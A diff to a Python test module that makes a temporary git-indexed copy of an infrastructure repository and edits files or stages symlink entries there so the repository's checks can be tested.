+            shutil.copyfile(ROOT / name, copy / name)
+    index = git(ROOT, "ls-files", "-z", "--stage").stdout
+    done = [git(copy, "init", "-q"), git(copy, "update-index", "-z", "--index-info", input=index)]
+    assert [d.returncode for d in done] == [0, 0], done
+    return copy
 
 
 class EditedCopy(unittest.TestCase):
     """What the checks above read, in a folder of its own."""
 
     def setUp(self):
-        self.copy = Path(tempfile.mkdtemp()) / "repository"
-        self.addCleanup(shutil.rmtree, self.copy.parent, ignore_errors=True)
-        sibling = "kubernetes/apps/infrastructure/security/openbao/router-sessions-provision-job.yaml"
-        for path in (TREE, PROOF, MODULE, APPS / "clusters/ai/flux-system", ROOT_CA, ROOT / sibling,
-                     *(APPS / name for name in APPLIED if name.startswith("clusters/"))):
-            to = self.copy / path.relative_to(ROOT)
-            to.parent.mkdir(parents=True, exist_ok=True)
-            shutil.copytree(path, to, ignore=shutil.ignore_patterns(".terraform*")) if path.is_dir() else shutil.copyfile(path, to)
+        self.copy = copied()
         places = {name: self.copy / globals()[name].relative_to(ROOT) for name in ("APPS", "TREE", "PROOF", "MODULE", "ROOT_CA")}
         moved = mock.patch.multiple(sys.modules[__name__], ROOT=self.copy, **places)
         moved.start()
         self.addCleanup(moved.stop)
 
+    def index(self, *args):
+        done = git(self.copy, "update-index", *args)
+        self.assertEqual(done.returncode, 0, done.stderr)
+
     @contextlib.contextmanager
     def edited(self, edits):
         before = {}
-        for name, old, new in edits:
-            path = APPS / name
-            text = before.setdefault(path, path.read_text(encoding="utf-8") if path.exists() else None) or ""
-            self.assertIn(old, text, name)
-            path.write_text(text.replace(old, new, 1) if old else text + new, encoding="utf-8", newline="\n")
         try:
+            for name, old, new in edits:
+                path = (ROOT if name.startswith("docs/") else APPS) / name
+                if old is LINK:  # as git has it, whatever this file system makes of one
+                    before[path] = LINK
+                    self.index("--add", "--cacheinfo", "120000,%s,%s" % ("1" * 40, path.relative_to(ROOT).as_posix()))
+                    continue
+                text = before.setdefault(path, path.read_text(encoding="utf-8") if path.exists() else None) or ""
+                self.assertIn(old, text, name)
+                path.parent.mkdir(parents=True, exist_ok=True)
+                path.write_text(text.replace(old, new, 1) if old else text + new, encoding="utf-8", newline="\n")
             yield
         finally:
             for path, text in before.items():
-                path.unlink() if text is None else path.write_text(text, encoding="utf-8", newline="\n")
+                if text is LINK:
+                    self.index("--force-remove", path.relative_to(ROOT).as_posix())
+                elif text is not None:
+                    path.write_text(text, encoding="utf-8", newline="\n")
+                elif path.exists():
+                    path.unlink()
 
 
 class Refusals(EditedCopy):
